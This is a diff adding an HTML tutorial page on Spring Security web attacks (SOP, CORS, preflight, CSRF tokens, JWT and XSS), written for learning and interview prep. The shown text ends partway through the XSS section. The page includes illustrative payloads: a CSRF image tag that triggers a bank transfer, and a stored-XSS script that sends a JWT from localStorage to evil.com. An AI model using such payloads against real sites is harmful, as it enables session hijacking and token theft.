@@ -1,0 +1,776 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8"/>
+<meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+<title>Spring Security Part 5 — CSRF, CORS, XSS & Web Security Attacks</title>
+<style>
+  :root{--bg:#0d1117;--bg2:#161b22;--bg3:#21262d;--border:#30363d;--text:#e6edf3;--text2:#8b949e;--green:#3fb950;--blue:#58a6ff;--orange:#d29922;--red:#f85149;--purple:#bc8cff;--cyan:#39d353;--yellow:#e3b341;--accent:#1f6feb;}
+  *{box-sizing:border-box;margin:0;padding:0;}
+  body{background:var(--bg);color:var(--text);font-family:'Segoe UI',system-ui,sans-serif;font-size:15px;line-height:1.7;}
+  .layout{display:flex;min-height:100vh;}
+  .sidebar{width:270px;background:var(--bg2);border-right:1px solid var(--border);position:sticky;top:0;height:100vh;overflow-y:auto;flex-shrink:0;padding:20px 0;}
+  .sb-brand{padding:0 20px 15px;border-bottom:1px solid var(--border);margin-bottom:10px;}
+  .sb-part{color:var(--blue);font-size:11px;font-weight:700;text-transform:uppercase;letter-spacing:1px;}
+  .sb-title{color:var(--text);font-size:13px;font-weight:600;margin-top:3px;}
+  .nav-sec{padding:10px 20px 4px;color:var(--text2);font-size:11px;text-transform:uppercase;letter-spacing:1px;margin-top:6px;}
+  .nav-item{display:block;padding:7px 20px;color:var(--text2);text-decoration:none;font-size:13px;border-left:3px solid transparent;transition:all .2s;}
+  .nav-item:hover,.nav-item.active{color:var(--blue);border-left-color:var(--blue);background:rgba(88,166,255,.05);}
+  .pb{position:fixed;top:0;left:0;height:3px;background:linear-gradient(90deg,var(--blue),var(--purple));width:0%;z-index:1000;transition:width .1s;}
+  .main{flex:1;max-width:920px;margin:0 auto;padding:40px 40px 80px;}
+  .hero{text-align:center;padding:50px 0 40px;border-bottom:1px solid var(--border);margin-bottom:50px;}
+  .hero h1{font-size:36px;font-weight:800;background:linear-gradient(135deg,var(--red),var(--orange));-webkit-background-clip:text;-webkit-text-fill-color:transparent;margin-bottom:10px;}
+  .hero .sub{color:var(--text2);font-size:16px;max-width:580px;margin:0 auto 18px;}
+  .badges{display:flex;gap:8px;justify-content:center;flex-wrap:wrap;}
+  .badge{background:var(--bg3);border:1px solid var(--border);color:var(--text2);font-size:12px;padding:3px 11px;border-radius:20px;}
+  .badge.b{border-color:var(--blue);color:var(--blue);}.badge.g{border-color:var(--green);color:var(--green);}.badge.r{border-color:var(--red);color:var(--red);}
+  .section{margin-bottom:60px;scroll-margin-top:20px;}
+  .sec-hdr{display:flex;align-items:center;gap:14px;margin-bottom:22px;padding-bottom:14px;border-bottom:1px solid var(--border);}
+  .sec-num{background:linear-gradient(135deg,var(--red),var(--orange));color:#fff;width:34px;height:34px;border-radius:50%;display:flex;align-items:center;justify-content:center;font-weight:700;font-size:14px;flex-shrink:0;}
+  .sec-title{font-size:22px;font-weight:700;}.sec-sub{color:var(--text2);font-size:13px;margin-top:2px;}
+  h2{font-size:18px;color:var(--blue);margin:26px 0 10px;}
+  h3{font-size:15px;color:var(--yellow);margin:16px 0 7px;}
+  p{margin-bottom:12px;color:#c9d1d9;}
+  ul,ol{padding-left:22px;margin-bottom:12px;}li{margin-bottom:5px;color:#c9d1d9;}strong{color:var(--text);}
+  .alert{border-radius:8px;padding:12px 16px;margin:15px 0;display:flex;gap:10px;align-items:flex-start;font-size:14px;}
+  .alert-icon{font-size:16px;flex-shrink:0;margin-top:1px;}
+  .alert.info{background:rgba(88,166,255,.07);border:1px solid rgba(88,166,255,.3);}
+  .alert.warn{background:rgba(210,153,34,.07);border:1px solid rgba(210,153,34,.3);}
+  .alert.danger{background:rgba(248,81,73,.07);border:1px solid rgba(248,81,73,.3);}
+  .alert.success{background:rgba(63,185,80,.07);border:1px solid rgba(63,185,80,.3);}
+  .alert.tip{background:rgba(188,140,255,.07);border:1px solid rgba(188,140,255,.3);}
+  .card{background:var(--bg2);border:1px solid var(--border);border-radius:10px;padding:17px;margin-bottom:13px;}
+  .card.blue{border-left:4px solid var(--blue);}.card.green{border-left:4px solid var(--green);}.card.red{border-left:4px solid var(--red);}.card.orange{border-left:4px solid var(--orange);}.card.purple{border-left:4px solid var(--purple);}.card.yellow{border-left:4px solid var(--yellow);}
+  .card-title{font-weight:700;margin-bottom:7px;font-size:14px;}
+  .ibox{background:linear-gradient(135deg,rgba(63,185,80,.04),rgba(88,166,255,.04));border:1px solid var(--green);border-radius:10px;padding:15px 17px;margin:16px 0;}
+  .ibox .lbl{color:var(--green);font-weight:700;font-size:11px;text-transform:uppercase;letter-spacing:1px;margin-bottom:7px;}
+  .analogy{background:linear-gradient(135deg,rgba(188,140,255,.04),rgba(88,166,255,.04));border:1px solid var(--purple);border-radius:10px;padding:15px 17px;margin:15px 0;}
+  .analogy .lbl{color:var(--purple);font-size:11px;text-transform:uppercase;letter-spacing:1px;font-weight:700;margin-bottom:7px;}
+  .attack-box{background:linear-gradient(135deg,rgba(248,81,73,.04),rgba(210,153,34,.04));border:1px solid var(--red);border-radius:10px;padding:15px 17px;margin:15px 0;}
+  .attack-box .lbl{color:var(--red);font-size:11px;text-transform:uppercase;letter-spacing:1px;font-weight:700;margin-bottom:7px;}
+  pre{background:#010409;border:1px solid var(--border);border-radius:8px;padding:15px;overflow-x:auto;margin:13px 0;font-size:13px;line-height:1.65;}
+  code{font-family:'Cascadia Code','Fira Code',Consolas,monospace;}
+  .ic{background:var(--bg3);border:1px solid var(--border);border-radius:4px;padding:1px 5px;font-family:monospace;font-size:13px;color:var(--cyan);}
+  .kw{color:#ff7b72;}.cl{color:#79c0ff;}.st{color:#a5d6ff;}.cm{color:#8b949e;font-style:italic;}.an{color:#ffa657;}.fn{color:#d2a8ff;}
+  table{width:100%;border-collapse:collapse;margin:13px 0;font-size:14px;}
+  th{background:var(--bg3);color:var(--blue);padding:9px 13px;text-align:left;border:1px solid var(--border);font-weight:600;}
+  td{padding:9px 13px;border:1px solid var(--border);vertical-align:top;}
+  tr:nth-child(even) td{background:rgba(255,255,255,.015);}
+  .flow{display:flex;align-items:center;flex-wrap:wrap;gap:7px;margin:14px 0;padding:16px;background:var(--bg2);border-radius:10px;border:1px solid var(--border);}
+  .fb{background:var(--bg3);border:1px solid var(--border);border-radius:6px;padding:7px 12px;font-size:13px;text-align:center;}
+  .fb.blue{border-color:var(--blue);color:var(--blue);}.fb.green{border-color:var(--green);color:var(--green);}.fb.red{border-color:var(--red);color:var(--red);}.fb.purple{border-color:var(--purple);color:var(--purple);}.fb.orange{border-color:var(--orange);color:var(--orange);}.fb.yellow{border-color:var(--yellow);color:var(--yellow);}
+  .fa{color:var(--text2);font-size:15px;}
+  .bflow{background:var(--bg2);border:1px solid var(--border);border-radius:12px;padding:20px;margin:16px 0;}
+  .bstep{display:flex;gap:13px;margin-bottom:13px;align-items:flex-start;}
+  .snum{background:var(--accent);color:#fff;width:25px;height:25px;border-radius:50%;display:flex;align-items:center;justify-content:center;font-weight:700;font-size:11px;flex-shrink:0;}
+  .snum.red{background:var(--red);}
+  .scon{flex:1;}.stitle{font-weight:600;margin-bottom:2px;font-size:14px;}.sdesc{color:var(--text2);font-size:13px;}
+  .conn{margin-left:12px;border-left:2px dashed var(--border);height:11px;}
+  .grid2{display:grid;grid-template-columns:1fr 1fr;gap:13px;margin:13px 0;}
+  details{background:var(--bg2);border:1px solid var(--border);border-radius:8px;margin-bottom:10px;}
+  summary{padding:12px 16px;cursor:pointer;font-weight:600;color:var(--text);list-style:none;display:flex;justify-content:space-between;align-items:center;user-select:none;font-size:14px;}
+  summary::-webkit-details-marker{display:none;}summary::after{content:'+';color:var(--blue);font-size:17px;}
+  details[open] summary::after{content:'−';}details[open] summary{border-bottom:1px solid var(--border);}
+  .dbody{padding:14px 16px;font-size:14px;}.qnum{color:var(--blue);font-weight:700;font-size:11px;text-transform:uppercase;margin-bottom:3px;}
+  .mem{background:var(--bg2);border:1px dashed var(--yellow);border-radius:8px;padding:12px 16px;margin-bottom:9px;}
+  .mem .trick{color:var(--yellow);font-weight:700;font-size:14px;margin-bottom:3px;}.mem .exp{color:var(--text2);font-size:13px;}
+  .origin-box{display:flex;gap:8px;align-items:center;background:var(--bg3);border:1px solid var(--border);border-radius:8px;padding:12px 16px;margin:8px 0;font-family:monospace;font-size:13px;}
+  .origin-part{padding:3px 8px;border-radius:4px;font-weight:600;}
+  .origin-part.proto{background:rgba(88,166,255,.15);color:var(--blue);}
+  .origin-part.host{background:rgba(63,185,80,.15);color:var(--green);}
+  .origin-part.port{background:rgba(210,153,34,.15);color:var(--orange);}
+  @media(max-width:768px){.sidebar{display:none;}.main{padding:20px;}.grid2{grid-template-columns:1fr;}.hero h1{font-size:24px;}}
+</style>
+</head>
+<body>
+<div class="pb" id="pb"></div>
+<div class="layout">
+
+<nav class="sidebar">
+  <div class="sb-brand">
+    <div class="sb-part">Spring Security</div>
+    <div class="sb-title">Part 5 — Web Security Attacks</div>
+  </div>
+  <div class="nav-sec">Sections</div>
+  <a href="#s1" class="nav-item">1. Why Web Attacks Exist</a>
+  <a href="#s2" class="nav-item">2. Same-Origin Policy</a>
+  <a href="#s3" class="nav-item">3. CORS</a>
+  <a href="#s4" class="nav-item">4. Preflight Requests</a>
+  <a href="#s5" class="nav-item">5. CSRF Attack</a>
+  <a href="#s6" class="nav-item">6. CSRF Token Defense</a>
+  <a href="#s7" class="nav-item">7. Why JWT APIs Disable CSRF</a>
+  <a href="#s8" class="nav-item">8. XSS Attack</a>
+  <a href="#s9" class="nav-item">9. SQL Injection</a>
+  <a href="#s10" class="nav-item">10. Security Headers</a>
+  <a href="#s11" class="nav-item">11. Spring Security Config</a>
+  <a href="#s12" class="nav-item">12. Common Mistakes</a>
+  <div class="nav-sec">Review</div>
+  <a href="#interview" class="nav-item">🎯 Interview Q&A</a>
+  <a href="#quiz" class="nav-item">📝 Quiz (20 Qs)</a>
+  <a href="#memory" class="nav-item">🧠 Never Forget</a>
+</nav>
+
+<main class="main">
+<div class="hero">
+  <h1>Spring Security Part 5</h1>
+  <p class="sub">CSRF, CORS, XSS & Web Security Attacks — Understand how attackers think so you can defend correctly.</p>
+  <div class="badges">
+    <span class="badge r">Attack-First Thinking</span>
+    <span class="badge b">Spring Boot 3+</span>
+    <span class="badge g">Interview Ready</span>
+    <span class="badge">12 Sections</span>
+    <span class="badge">10 Interview Q&A</span>
+    <span class="badge">20 Quiz Questions</span>
+  </div>
+</div>
+
+<div class="alert info">
+  <span class="alert-icon">🎯</span>
+  <div><strong>Goal of Part 5:</strong> Stop blindly copy-pasting <code>.csrf(csrf -> csrf.disable())</code> without knowing what you're doing. After this, you'll know exactly what CSRF is, why CORS exists, how XSS steals tokens, and when enabling or disabling each protection is the RIGHT call.</div>
+</div>
+
+<!-- S1 -->
+<div class="section" id="s1">
+  <div class="sec-hdr"><div class="sec-num">1</div><div><div class="sec-title">Why Web Security Attacks Exist</div><div class="sec-sub">Browsers are helpful — which makes them dangerous</div></div></div>
+
+  <p>The browser is the most trust-extending software ever built. It automatically handles cookies, maintains sessions, follows redirects, runs JavaScript from third parties, and sends credentials to servers. All of this "helpful" behavior is exactly what attackers exploit.</p>
+
+  <div class="analogy">
+    <div class="lbl">🤝 The Trust Problem</div>
+    <p>When you're logged into your bank at <strong>mybank.com</strong>, your browser holds a session cookie. The browser is designed to automatically attach this cookie to EVERY request to mybank.com — regardless of which website <em>triggered</em> that request. You visit a malicious site. That site makes your browser send a request to mybank.com. Your browser obediently attaches your bank cookie. The bank sees a valid authenticated request. Money transferred.</p>
+    <p>The browser was just doing its job. That's the problem.</p>
+  </div>
+
+  <h2>The Three Root Causes of Web Attacks</h2>
+  <div class="grid2">
+    <div class="card red">
+      <div class="card-title">🍪 Browsers auto-send cookies</div>
+      <p>Any page on the internet can trigger a request to your bank. Your browser automatically includes cookies. The bank can't tell if you clicked a button or a hacker's site triggered the request.</p>
+    </div>
+    <div class="card orange">
+      <div class="card-title">📜 Browsers execute any JavaScript</div>
+      <p>Injected scripts run with the same trust as the page's own scripts. XSS exploits this — inject a script, steal tokens, make API calls on behalf of the user.</p>
+    </div>
+  </div>
+  <div class="card purple">
+    <div class="card-title">🔗 URLs are guessable</div>
+    <p>API endpoints follow patterns (/api/users/123/delete). If authorization isn't enforced server-side, knowing the URL is enough to exploit it. Frontend-hidden buttons don't prevent direct API calls.</p>
+  </div>
+
+  <div class="alert danger">
+    <span class="alert-icon">⚡</span>
+    <div><strong>The Golden Rule:</strong> Frontend security is UX. Backend security is actual security. Every attack in this section works because the backend trusted the browser's behavior too much. The browser is in the attacker's control — never trust it unconditionally.</div>
+  </div>
+</div>
+
+<!-- S2 -->
+<div class="section" id="s2">
+  <div class="sec-hdr"><div class="sec-num">2</div><div><div class="sec-title">Same-Origin Policy (SOP)</div><div class="sec-sub">The browser's first line of defense — and why it exists</div></div></div>
+
+  <h2>What is an "Origin"?</h2>
+  <p>An origin is the combination of <strong>protocol + domain + port</strong>. All three must match to be considered "same origin."</p>
+
+  <div class="origin-box">
+    <span class="origin-part proto">https://</span>
+    <span class="origin-part host">example.com</span>
+    <span class="origin-part port">:443</span>
+    <span style="color:var(--text2); margin-left:8px">← Protocol + Host + Port = Origin</span>
+  </div>
+
+  <h2>Same vs Different Origin Examples</h2>
+  <table>
+    <tr><th>URL</th><th>Same origin as https://example.com:443?</th><th>Reason</th></tr>
+    <tr><td>https://example.com/path</td><td>✅ Yes</td><td>Same protocol, domain, port</td></tr>
+    <tr><td>http://example.com</td><td>❌ No</td><td>Different protocol (http vs https)</td></tr>
+    <tr><td>https://api.example.com</td><td>❌ No</td><td>Different subdomain</td></tr>
+    <tr><td>https://example.com:8080</td><td>❌ No</td><td>Different port</td></tr>
+    <tr><td>https://evil.com</td><td>❌ No</td><td>Different domain</td></tr>
+  </table>
+
+  <h2>What SOP Does</h2>
+  <p>The browser's Same-Origin Policy prevents JavaScript on one origin from <strong>reading responses</strong> from a different origin. For example: JavaScript on <span class="ic">evil.com</span> cannot read the response from <span class="ic">mybank.com</span> APIs.</p>
+
+  <div class="alert warn">
+    <span class="alert-icon">⚠️</span>
+    <div><strong>SOP controls response reading, NOT request sending.</strong> Evil.com CAN trigger a request to mybank.com. The browser WILL send cookies with it. But evil.com's JavaScript cannot read the response. This distinction is critical — CSRF abuses the "can send" part; SOP only blocks the "can read" part.</div>
+  </div>
+
+  <div class="ibox">
+    <div class="lbl">🎯 Interview Answer</div>
+    <p><strong>"What is Same-Origin Policy and what does it protect against?"</strong> — SOP is a browser security mechanism that prevents JavaScript from reading responses from a different origin (different protocol/domain/port). It prevents cross-origin data theft — malicious scripts on evil.com can't read your bank balance from bank.com. However, SOP does NOT prevent cross-origin requests from being sent — only reading the response. CSRF exploits this gap.</p>
+  </div>
+</div>
+
+<!-- S3 -->
+<div class="section" id="s3">
+  <div class="sec-hdr"><div class="sec-num">3</div><div><div class="sec-title">CORS — Cross-Origin Resource Sharing</div><div class="sec-sub">The controlled exception to SOP — your frontend and backend can work together</div></div></div>
+
+  <h2>Why CORS Was Needed</h2>
+  <p>Modern apps separate frontend and backend: React on <span class="ic">localhost:3000</span> or <span class="ic">app.example.com</span>, Spring Boot on <span class="ic">localhost:8080</span> or <span class="ic">api.example.com</span>. These are different origins. SOP would block all API calls. CORS is the mechanism to selectively relax SOP for trusted origins.</p>
+
+  <div class="analogy">
+    <div class="lbl">🛂 Border Control Analogy</div>
+    <p><strong>SOP</strong> = Every country has a border. You can't just walk across.</p>
+    <p><strong>CORS</strong> = A visa system. Country A (api.example.com) can issue a visa saying "Citizens of Country B (app.example.com) are allowed in." Other countries are still blocked. The border is still there — you've just created an approved list.</p>
+  </div>
+
+  <h2>How CORS Works — The HTTP Headers</h2>
+  <p>CORS is enforced by the <strong>browser</strong>, not the backend. The backend controls which origins are allowed by responding with CORS headers. The browser reads these headers and decides whether to let the JavaScript see the response.</p>
+
+  <div class="flow">
+    <div class="fb blue">JS on app.example.com<br/><small>calls api.example.com</small></div>
+    <div class="fa">→</div>
+    <div class="fb orange">Browser sends request<br/><small>+ Origin: app.example.com</small></div>
+    <div class="fa">→</div>
+    <div class="fb green">Backend responds<br/><small>+ Access-Control-Allow-Origin: app.example.com</small></div>
+    <div class="fa">→</div>
+    <div class="fb purple">Browser checks header<br/><small>Origin matches → allow JS to read response</small></div>
+  </div>
+
+  <h2>Key CORS Response Headers</h2>
+  <table>
+    <tr><th>Header</th><th>Purpose</th><th>Example</th></tr>
+    <tr><td><code>Access-Control-Allow-Origin</code></td><td>Which origin is allowed</td><td><code>https://app.example.com</code> or <code>*</code></td></tr>
+    <tr><td><code>Access-Control-Allow-Methods</code></td><td>Allowed HTTP methods</td><td><code>GET, POST, PUT, DELETE</code></td></tr>
+    <tr><td><code>Access-Control-Allow-Headers</code></td><td>Allowed request headers</td><td><code>Authorization, Content-Type</code></td></tr>
+    <tr><td><code>Access-Control-Allow-Credentials</code></td><td>Allow cookies/auth with request</td><td><code>true</code></td></tr>
+    <tr><td><code>Access-Control-Max-Age</code></td><td>How long to cache preflight</td><td><code>3600</code></td></tr>
+  </table>
+
+  <div class="alert danger">
+    <span class="alert-icon">🔥</span>
+    <div><strong>Never use <code>Access-Control-Allow-Origin: *</code> with <code>Access-Control-Allow-Credentials: true</code>.</strong> This combination is invalid and browsers reject it. More importantly, wildcard (*) with credentials would allow ANY website to make authenticated requests to your API. Always specify exact trusted origins for production APIs that handle authentication.</div>
+  </div>
+</div>
+
+<!-- S4 -->
+<div class="section" id="s4">
+  <div class="sec-hdr"><div class="sec-num">4</div><div><div class="sec-title">Preflight Requests</div><div class="sec-sub">The browser's "May I?" check before sending complex requests</div></div></div>
+
+  <h2>What Is a Preflight?</h2>
+  <p>For "non-simple" requests (custom headers, Content-Type: application/json, PUT/DELETE methods), the browser first sends an automatic <strong>OPTIONS request</strong> to ask the server "are you ok with me sending this?" The actual request is only sent if the server responds with appropriate CORS headers.</p>
+
+  <h2>Simple vs Non-Simple Requests</h2>
+  <div class="grid2">
+    <div class="card green">
+      <div class="card-title">✅ Simple Requests (No Preflight)</div>
+      <ul style="margin:0; font-size:13px">
+        <li>Method: GET, POST, HEAD only</li>
+        <li>Content-Type: application/x-www-form-urlencoded, multipart/form-data, or text/plain</li>
+        <li>No custom headers (like Authorization)</li>
+      </ul>
+    </div>
+    <div class="card orange">
+      <div class="card-title">⚡ Non-Simple Requests (Preflight triggered)</div>
+      <ul style="margin:0; font-size:13px">
+        <li>Method: PUT, DELETE, PATCH</li>
+        <li>Content-Type: application/json</li>
+        <li>Any custom headers (Authorization, X-Custom-Header)</li>
+      </ul>
+    </div>
+  </div>
+
+  <h2>Preflight Flow</h2>
+  <div class="bflow">
+    <div class="bstep"><div class="snum">1</div><div class="scon"><div class="stitle">Browser wants to send: POST /api/login with Content-Type: application/json</div><div class="sdesc">This is non-simple (JSON content type). Preflight is triggered automatically.</div></div></div>
+    <div class="conn"></div>
+    <div class="bstep"><div class="snum">2</div><div class="scon"><div class="stitle">Browser sends OPTIONS request first</div><div class="sdesc">OPTIONS /api/login<br/>Origin: https://app.example.com<br/>Access-Control-Request-Method: POST<br/>Access-Control-Request-Headers: Content-Type, Authorization</div></div></div>
+    <div class="conn"></div>
+    <div class="bstep"><div class="snum">3</div><div class="scon"><div class="stitle">Server responds with CORS permissions</div><div class="sdesc">Access-Control-Allow-Origin: https://app.example.com<br/>Access-Control-Allow-Methods: GET, POST, PUT, DELETE<br/>Access-Control-Allow-Headers: Content-Type, Authorization<br/>Access-Control-Max-Age: 3600</div></div></div>
+    <div class="conn"></div>
+    <div class="bstep"><div class="snum">4</div><div class="scon"><div class="stitle">Browser validates response</div><div class="sdesc">Origin allowed ✓, method allowed ✓, headers allowed ✓ → proceeds with actual request</div></div></div>
+    <div class="conn"></div>
+    <div class="bstep"><div class="snum">5</div><div class="scon"><div class="stitle">Actual POST /api/login sent</div><div class="sdesc">Only now does the real request go. The preflight response is cached for Access-Control-Max-Age seconds.</div></div></div>
+  </div>
+
+  <div class="alert warn">
+    <span class="alert-icon">⚠️</span>
+    <div><strong>Common mistake:</strong> If your Spring Security config blocks OPTIONS requests (by requiring authentication), preflight fails and your API appears broken for cross-origin clients. Always <code>.requestMatchers(HttpMethod.OPTIONS, "/**").permitAll()</code> or configure CORS properly so Spring handles OPTIONS.</div>
+  </div>
+</div>
+
+<!-- S5 -->
+<div class="section" id="s5">
+  <div class="sec-hdr"><div class="sec-num">5</div><div><div class="sec-title">CSRF — Cross-Site Request Forgery</div><div class="sec-sub">The most misunderstood web attack — and why your bank is vulnerable without CSRF protection</div></div></div>
+
+  <h2>The Core Problem: Cookies Are Automatic</h2>
+  <p>When a user is logged into <span class="ic">mybank.com</span>, the browser holds a session cookie. <strong>The browser sends this cookie automatically with EVERY request to mybank.com</strong> — regardless of which website triggered the request. The bank sees a valid authenticated request. But it was actually triggered by an attacker's page.</p>
+
+  <div class="attack-box">
+    <div class="lbl">💀 CSRF Attack — Bank Transfer</div>
+    <ol>
+      <li>Victim logs into <strong>mybank.com</strong>. Browser stores session cookie: <code>JSESSIONID=abc123</code></li>
+      <li>Victim visits <strong>evil-site.com</strong> (maybe from a phishing email)</li>
+      <li>evil-site.com contains a hidden form or image tag that triggers: <br/><code>&lt;img src="https://mybank.com/transfer?to=hacker&amount=5000"&gt;</code></li>
+      <li>Browser loads the image → automatically sends request to mybank.com → automatically attaches <code>JSESSIONID=abc123</code> cookie</li>
+      <li>mybank.com sees: valid session + transfer request = executes transfer</li>
+      <li><strong>Money transferred. Victim never clicked anything on the bank site.</strong></li>
+    </ol>
+  </div>
+
+  <h2>Why This Works</h2>
+  <p>The browser cannot tell whether the request was initiated by the user on the bank's page or by evil-site.com. Both result in a request with the same cookies. The bank can't distinguish them either — both look identical.</p>
+
+  <div class="flow">
+    <div class="fb red">evil-site.com<br/><small>loads in browser</small></div>
+    <div class="fa">→</div>
+    <div class="fb red">Triggers hidden<br/>request to mybank.com</div>
+    <div class="fa">→</div>
+    <div class="fb orange">Browser auto-attaches<br/>bank cookie 🍪</div>
+    <div class="fa">→</div>
+    <div class="fb orange">mybank.com receives<br/>valid authenticated request</div>
+    <div class="fa">→</div>
+    <div class="fb red">Transfer executed<br/>💸</div>
+  </div>
+
+  <div class="ibox">
+    <div class="lbl">🎯 Interview Answer</div>
+    <p><strong>"What is CSRF and why is it dangerous?"</strong> — CSRF exploits the browser's automatic cookie-sending behavior. When a user is authenticated (session cookie), a malicious website can trigger state-changing requests to the victim's trusted site. The browser automatically includes the session cookie, making the server think the user initiated the request. The attack succeeds because: (1) user is authenticated, (2) browser sends cookies automatically, (3) server can't distinguish attacker-triggered requests from user-initiated ones.</p>
+  </div>
+</div>
+
+<!-- S6 -->
+<div class="section" id="s6">
+  <div class="sec-hdr"><div class="sec-num">6</div><div><div class="sec-title">CSRF Token Defense</div><div class="sec-sub">The Synchronizer Token Pattern — how Spring blocks forged requests</div></div></div>
+
+  <h2>The Defense Idea</h2>
+  <p>Cookies are sent automatically — so cookies alone can't prove user intent. But what if we require a <strong>secret token</strong> that only the legitimate frontend page has? The attacker's site can't read this token (SOP prevents cross-origin reads), so it can't include it. The backend rejects requests without the valid token.</p>
+
+  <div class="bflow">
+    <div class="bstep"><div class="snum">1</div><div class="scon"><div class="stitle">User loads the bank page</div><div class="sdesc">Server generates a unique, random CSRF token and embeds it in the HTML (hidden form field or cookie readable only by same-origin JS)</div></div></div>
+    <div class="conn"></div>
+    <div class="bstep"><div class="snum">2</div><div class="scon"><div class="stitle">Bank page stores CSRF token</div><div class="sdesc">As a hidden form field: &lt;input type="hidden" name="_csrf" value="x9a7bc..."&gt;<br/>Or in a JS-readable cookie, sent back in X-CSRF-TOKEN header by the frontend</div></div></div>
+    <div class="conn"></div>
+    <div class="bstep"><div class="snum">3</div><div class="scon"><div class="stitle">User submits form (legitimate)</div><div class="sdesc">Request includes: session cookie (auto) + CSRF token (explicitly included by bank's JS or form). Both present → server allows.</div></div></div>
+    <div class="conn"></div>
+    <div class="bstep"><div class="snum">4</div><div class="scon"><div class="stitle">Attacker tries CSRF attack</div><div class="sdesc">evil-site.com can trigger the request and browser sends session cookie automatically. But evil-site.com cannot READ the CSRF token from bank.com (SOP blocks cross-origin reads). Request missing CSRF token → server rejects → 403.</div></div></div>
+  </div>
+
+  <h2>Why Attackers Can't Steal the CSRF Token</h2>
+  <p>The CSRF token is either: (a) in the HTML page body — attacker can't read bank.com's HTML, or (b) in a cookie with the same-site restriction — JavaScript from evil.com can't read bank.com's cookies. Either way, SOP protects the token. The attacker is stuck: they can trigger requests but can't include the required token.</p>
+
+  <div class="alert info">
+    <span class="alert-icon">💡</span>
+    <div><strong>CSRF protection only works for state-changing requests (POST, PUT, DELETE).</strong> GET requests should never change state on the server (idempotency principle). Spring Security applies CSRF validation only to state-changing methods by default.</div>
+  </div>
+</div>
+
+<!-- S7 -->
+<div class="section" id="s7">
+  <div class="sec-hdr"><div class="sec-num">7</div><div><div class="sec-title">Why JWT APIs Disable CSRF</div><div class="sec-sub">The most common Spring Security config decision — and the real reason behind it</div></div></div>
+
+  <h2>The Key Insight: What Gets Sent Automatically</h2>
+  <p>CSRF works because <strong>cookies are sent automatically</strong> by the browser. JWT tokens in <strong>Authorization headers are NOT sent automatically</strong>. A browser will never automatically include a custom HTTP header on a cross-site request. Only code (JavaScript) can set custom headers — and cross-origin JavaScript is blocked by SOP.</p>
+
+  <div class="grid2">
+    <div class="card orange">
+      <div class="card-title">🍪 Session-Based Auth — CSRF Risk</div>
+      <pre style="margin:8px 0; font-size:12px"><code><span class="cm">// evil-site.com can trigger:</span>
+&lt;img src=<span class="st">"https://bank.com/transfer?amount=5000"</span>&gt;
+<span class="cm">// Browser AUTOMATICALLY attaches:</span>
+Cookie: JSESSIONID=abc123  <span class="cm">← victim's session</span>
+<span class="cm">// Attack succeeds ✗</span></code></pre>
+      <p style="color:var(--red); font-size:13px; margin:0">CSRF protection REQUIRED</p>
+    </div>
+    <div class="card green">
+      <div class="card-title">🔑 JWT Auth — CSRF Safe</div>
+      <pre style="margin:8px 0; font-size:12px"><code><span class="cm">// evil-site.com triggers same request</span>
+<span class="cm">// Browser sends NO auth automatically</span>
+<span class="cm">// The request arrives WITHOUT:</span>
+Authorization: Bearer eyJ...  <span class="cm">← NOT auto-sent</span>
+<span class="cm">// Server: no auth → 401. Attack fails ✓</span></code></pre>
+      <p style="color:var(--green); font-size:13px; margin:0">CSRF protection UNNECESSARY</p>
+    </div>
+  </div>
+
+  <h2>The Rule</h2>
+  <table>
+    <tr><th>Authentication Method</th><th>CSRF Needed?</th><th>Why</th></tr>
+    <tr><td>Session + Cookies (traditional web app)</td><td>✅ YES</td><td>Cookies auto-sent by browser — forged requests carry valid auth</td></tr>
+    <tr><td>JWT in Authorization header (REST API)</td><td>❌ NO</td><td>Headers not auto-sent cross-site — attacker's request has no auth</td></tr>
+    <tr><td>JWT stored in HttpOnly cookie</td><td>⚠️ YES</td><td>If stored as cookie, it IS auto-sent — same risk as sessions</td></tr>
+  </table>
+
+  <div class="alert warn">
+    <span class="alert-icon">⚠️</span>
+    <div><strong>Edge case:</strong> If you store your JWT in an HttpOnly cookie (a valid security practice to prevent XSS theft), the cookie IS sent automatically by the browser. In that case, CSRF protection IS needed even for JWT-based systems. CSRF is about cookie automatic-sending, not about JWT vs sessions per se.</div>
+  </div>
+
+  <pre><code><span class="cm">// For stateless JWT APIs using Authorization header — disable CSRF safely</span>
+.csrf(csrf -> csrf.disable())
+
+<span class="cm">// For traditional session-based apps — keep CSRF enabled (Spring default)</span>
+<span class="cm">// CSRF is ENABLED by default in Spring Security — don't disable without reason</span></code></pre>
+</div>
+
+<!-- S8 -->
+<div class="section" id="s8">
+  <div class="sec-hdr"><div class="sec-num">8</div><div><div class="sec-title">XSS — Cross-Site Scripting</div><div class="sec-sub">When attackers inject scripts that run as if they were your application's own code</div></div></div>
+
+  <h2>What Is XSS?</h2>
+  <p>XSS occurs when an attacker injects malicious JavaScript into a web page that other users view. The browser executes the injected script with the same trust as the site's own scripts — giving the attacker access to cookies, localStorage, the DOM, and the ability to make API calls as the victim.</p>
+
+  <div class="attack-box">
+    <div class="lbl">💀 Stored XSS — Comment Section Attack</div>
+    <ol>
+      <li>Attacker submits a "comment" to your travel website: <code>&lt;script&gt;fetch('https://evil.com?token='+localStorage.getItem('jwt'))&lt;/script&gt;</code></li>
+      <li>Your backend saves this comment to the database (without sanitization)</li>
+      <li>Next user visits the page — browser renders the comments</li>
+      <li>Browser executes the script — sends the victim's JWT to attacker's server</li>
+      <li>Attacker now has a valid JWT and can impersonate the victim</li>
+    </ol>
+  </div>
+
+  <h2>Types of XSS</h2>
+  <table>
+    <tr><th>Type</th><th>How</th><th>Example</th></tr>
+    <tr><td><strong>Stored XSS</strong></td><td>Malicious script saved in DB, served to all users</td><td>Forum posts, comments, user profiles</td></tr>
+    <tr><td><strong>Reflected XSS</strong></td><td>Script in URL parameter, reflected back in response</td><td>/search?q=&lt;script&gt;...&lt;/script&gt;</td></tr>
+    <tr><td><strong>DOM XSS</strong></td><td>Script manipulates DOM via unsafe JS without server interaction</td><td>document.innerHTML = location.hash</td></tr>
+  </table>
+
+  <h2>XSS + localStorage = JWT Theft</h2>
+  <p>If your JWT is stored in <span class="ic">localStorage</span>, ANY JavaScript on the page can read it — including injected scripts. This is why storing JWTs in localStorage is risky. <span class="ic">HttpOnly cookies</span> are not accessible to JavaScript at all — XSS cannot steal them.</p>
+
+  <div class="grid2">
+    <div class="card red">
+      <div class="card-title">❌ localStorage JWT — XSS Vulnerable</div>
+      <pre style="margin:0; font-size:12px"><code><span class="cm">// Attacker's injected script can do:</span>
